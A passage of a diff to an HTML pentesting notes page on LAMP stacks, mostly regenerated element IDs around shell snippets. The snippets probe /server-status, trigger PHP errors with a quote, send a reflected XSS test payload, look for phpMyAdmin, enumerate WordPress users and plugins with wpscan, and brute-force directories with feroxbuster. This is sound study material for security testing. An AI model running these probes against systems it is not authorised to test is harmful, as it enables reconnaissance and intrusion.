-copyBtnbtn_2861baaded754ac7b1b5cfdd5092d8a9.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl http://$IP/server-status\n`);copyBtnbtn_2861baaded754ac7b1b5cfdd5092d8a9.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2861baaded754ac7b1b5cfdd5092d8a9.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_635bc621b2b04610ad47574a24228844=document.querySelector('button[name=btn_635bc621b2b04610ad47574a24228844]');
+copyBtnbtn_635bc621b2b04610ad47574a24228844.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl http://$IP/server-status\n`);copyBtnbtn_635bc621b2b04610ad47574a24228844.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_635bc621b2b04610ad47574a24228844.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">curl http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/server-status
-</pre>
+<pre class="src src-shell"><code>curl http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/server-status
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgfca0298" class="outline-3">
-<h3 id="orgfca0298">PHP Configuration Issues</h3>
-<div class="outline-text-3" id="text-orgfca0298">
+<div id="outline-container-org1399e0f" class="outline-3">
+<h3 id="org1399e0f">PHP Configuration Issues</h3>
+<div class="outline-text-3" id="text-org1399e0f">
 <p>
 Dangerous <code>php.ini</code> settings worth checking for:
 </p>
@@ -1326,38 +1326,38 @@ Dangerous <code>php.ini</code> settings worth checking for:
 Trigger PHP errors to check <code>display_errors</code>:
 </p>
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_7101864ba3664f80be0fb07647342ce0>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_cb2b9f6307b0446aab591bfd0923f9b7>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_7101864ba3664f80be0fb07647342ce0=document.querySelector('button[name=btn_7101864ba3664f80be0fb07647342ce0]');
-copyBtnbtn_7101864ba3664f80be0fb07647342ce0.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl \"http://$IP/page.php?id='\"\n`);copyBtnbtn_7101864ba3664f80be0fb07647342ce0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_7101864ba3664f80be0fb07647342ce0.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_cb2b9f6307b0446aab591bfd0923f9b7=document.querySelector('button[name=btn_cb2b9f6307b0446aab591bfd0923f9b7]');
+copyBtnbtn_cb2b9f6307b0446aab591bfd0923f9b7.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl \"http://$IP/page.php?id='\"\n`);copyBtnbtn_cb2b9f6307b0446aab591bfd0923f9b7.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_cb2b9f6307b0446aab591bfd0923f9b7.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">curl <span style="color: var(--clr-string); background-color: var(--bg-string);">"http://$IP/page.php?id='"</span>
-</pre>
+<pre class="src src-shell"><code>curl <span style="color: var(--clr-string); background-color: var(--bg-string);">"http://$IP/page.php?id='"</span>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org00b7e7d" class="outline-3">
-<h3 id="org00b7e7d">XSS</h3>
-<div class="outline-text-3" id="text-org00b7e7d">
+<div id="outline-container-org16aa950" class="outline-3">
+<h3 id="org16aa950">XSS</h3>
+<div class="outline-text-3" id="text-org16aa950">
 <p>
 PHP applications often reflect user input directly into HTML
 without encoding. Test all parameters:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_d350a956ca19440c9a6214a09c387a48>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_b846bd0dc030454995ef94a995397b5d>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_d350a956ca19440c9a6214a09c387a48=document.querySelector('button[name=btn_d350a956ca19440c9a6214a09c387a48]');
-copyBtnbtn_d350a956ca19440c9a6214a09c387a48.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl \"http://$IP/search.php?q=<script>alert(1)</script>\"\n`);copyBtnbtn_d350a956ca19440c9a6214a09c387a48.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d350a956ca19440c9a6214a09c387a48.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_b846bd0dc030454995ef94a995397b5d=document.querySelector('button[name=btn_b846bd0dc030454995ef94a995397b5d]');
+copyBtnbtn_b846bd0dc030454995ef94a995397b5d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl \"http://$IP/search.php?q=<script>alert(1)</script>\"\n`);copyBtnbtn_b846bd0dc030454995ef94a995397b5d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b846bd0dc030454995ef94a995397b5d.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">curl <span style="color: var(--clr-string); background-color: var(--bg-string);">"http://$IP/search.php?q=&lt;script&gt;alert(1)&lt;/script&gt;"</span>
-</pre>
+<pre class="src src-shell"><code>curl <span style="color: var(--clr-string); background-color: var(--bg-string);">"http://$IP/search.php?q=&lt;script&gt;alert(1)&lt;/script&gt;"</span>
+</code></pre>
 </div></div>
 
 <p>
@@ -1365,28 +1365,28 @@ See <a href="20260207T065314--cross-site-scripting__cybersecurity_technique.html
 </p>
 </div>
 </div>
-<div id="outline-container-org9552ab1" class="outline-3">
-<h3 id="org9552ab1">phpMyAdmin</h3>
-<div class="outline-text-3" id="text-org9552ab1">
+<div id="outline-container-orgefab97a" class="outline-3">
+<h3 id="orgefab97a">phpMyAdmin</h3>
+<div class="outline-text-3" id="text-orgefab97a">
 <p>
 phpMyAdmin is frequently installed alongside LAMP stacks for
 database management and left accessible:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e7fc3ec9db6447c69d9955ebd1fc6a98>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_cf964b1f99a04ac3a78b2282bf561184>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_e7fc3ec9db6447c69d9955ebd1fc6a98=document.querySelector('button[name=btn_e7fc3ec9db6447c69d9955ebd1fc6a98]');
-copyBtnbtn_e7fc3ec9db6447c69d9955ebd1fc6a98.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Common paths\ncurl http://$IP/phpmyadmin/\ncurl http://$IP/pma/\ncurl http://$IP/mysql/\n`);copyBtnbtn_e7fc3ec9db6447c69d9955ebd1fc6a98.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e7fc3ec9db6447c69d9955ebd1fc6a98.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_cf964b1f99a04ac3a78b2282bf561184=document.querySelector('button[name=btn_cf964b1f99a04ac3a78b2282bf561184]');
+copyBtnbtn_cf964b1f99a04ac3a78b2282bf561184.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Common paths\ncurl http://$IP/phpmyadmin/\ncurl http://$IP/pma/\ncurl http://$IP/mysql/\n`);copyBtnbtn_cf964b1f99a04ac3a78b2282bf561184.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_cf964b1f99a04ac3a78b2282bf561184.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Common paths
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Common paths
 </span>curl http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/phpmyadmin/
 curl http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/pma/
 curl http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/mysql/
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1396,37 +1396,37 @@ file write — equivalent to a shell.
 </p>
 </div>
 </div>
-<div id="outline-container-org50c67ad" class="outline-3">
-<h3 id="org50c67ad">WordPress and Common CMS</h3>
-<div class="outline-text-3" id="text-org50c67ad">
+<div id="outline-container-org26d6f61" class="outline-3">
+<h3 id="org26d6f61">WordPress and Common CMS</h3>
+<div class="outline-text-3" id="text-org26d6f61">
 <p>
 LAMP stacks frequently run WordPress, Joomla, or Drupal. Check:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_44641e62eabe4f60b027f28dcfe39f0f>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_9b62ff5c59224166a1c7945f0cb7bc4d>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_44641e62eabe4f60b027f28dcfe39f0f=document.querySelector('button[name=btn_44641e62eabe4f60b027f28dcfe39f0f]');
-copyBtnbtn_44641e62eabe4f60b027f28dcfe39f0f.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# WordPress detection\ncurl http://$IP/wp-login.php\ncurl http://$IP/wp-admin/\ncurl http://$IP/xmlrpc.php\n\n# WPScan for WordPress enumeration\nwpscan --url http://$IP --enumerate u,p,t\n`);copyBtnbtn_44641e62eabe4f60b027f28dcfe39f0f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_44641e62eabe4f60b027f28dcfe39f0f.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_9b62ff5c59224166a1c7945f0cb7bc4d=document.querySelector('button[name=btn_9b62ff5c59224166a1c7945f0cb7bc4d]');
+copyBtnbtn_9b62ff5c59224166a1c7945f0cb7bc4d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# WordPress detection\ncurl http://$IP/wp-login.php\ncurl http://$IP/wp-admin/\ncurl http://$IP/xmlrpc.php\n\n# WPScan for WordPress enumeration\nwpscan --url http://$IP --enumerate u,p,t\n`);copyBtnbtn_9b62ff5c59224166a1c7945f0cb7bc4d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9b62ff5c59224166a1c7945f0cb7bc4d.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">WordPress detection
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">WordPress detection
 </span>curl http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/wp-login.php
 curl http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/wp-admin/
 curl http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>/xmlrpc.php
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">WPScan for WordPress enumeration
 </span>wpscan --url http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span> --enumerate u,p,t
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org0e523f5" class="outline-2">
-<h2 id="org0e523f5">Enumeration Tips</h2>
-<div class="outline-text-2" id="text-org0e523f5">
+<div id="outline-container-org2971e69" class="outline-2">
+<h2 id="org2971e69">Enumeration Tips</h2>
+<div class="outline-text-2" id="text-org2971e69">
 <ul class="org-ul">
 <li>Always check for <code>phpinfo.php</code>, <code>info.php</code>, <code>test.php</code> —
 extremely common and reveals full PHP and server configuration</li>
@@ -1441,24 +1441,24 @@ applications</li>
 </ul>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_3f3df0db57ad461584d72d2c54b2ff20>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_21b08b7eac504cf3a296fdb10acbff94>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_3f3df0db57ad461584d72d2c54b2ff20=document.querySelector('button[name=btn_3f3df0db57ad461584d72d2c54b2ff20]');
-copyBtnbtn_3f3df0db57ad461584d72d2c54b2ff20.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`feroxbuster -u http://$IP \\\n  -w /usr/share/wordlists/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt \\\n  -x php,html,txt,bak,old,zip,tar.gz\n`);copyBtnbtn_3f3df0db57ad461584d72d2c54b2ff20.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3f3df0db57ad461584d72d2c54b2ff20.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_21b08b7eac504cf3a296fdb10acbff94=document.querySelector('button[name=btn_21b08b7eac504cf3a296fdb10acbff94]');
+copyBtnbtn_21b08b7eac504cf3a296fdb10acbff94.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`feroxbuster -u http://$IP \\\n  -w /usr/share/wordlists/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt \\\n  -x php,html,txt,bak,old,zip,tar.gz\n`);copyBtnbtn_21b08b7eac504cf3a296fdb10acbff94.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_21b08b7eac504cf3a296fdb10acbff94.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">feroxbuster -u http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span> <span style="color: #2fafff;">\</span>
+<pre class="src src-shell"><code>feroxbuster -u http://$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span> <span style="color: #2fafff;">\</span>
   -w /usr/share/wordlists/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt <span style="color: #2fafff;">\</span>
   -x php,html,txt,bak,old,zip,tar.gz
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf871efd" class="outline-2">
-<h2 id="orgf871efd">Tips</h2>
-<div class="outline-text-2" id="text-orgf871efd">
+<div id="outline-container-org39822a9" class="outline-2">
+<h2 id="org39822a9">Tips</h2>
+<div class="outline-text-2" id="text-org39822a9">
 <ul class="org-ul">
 <li>LFI is the highest-value finding in a LAMP application — always
 test file parameters thoroughly including PHP wrappers</li>
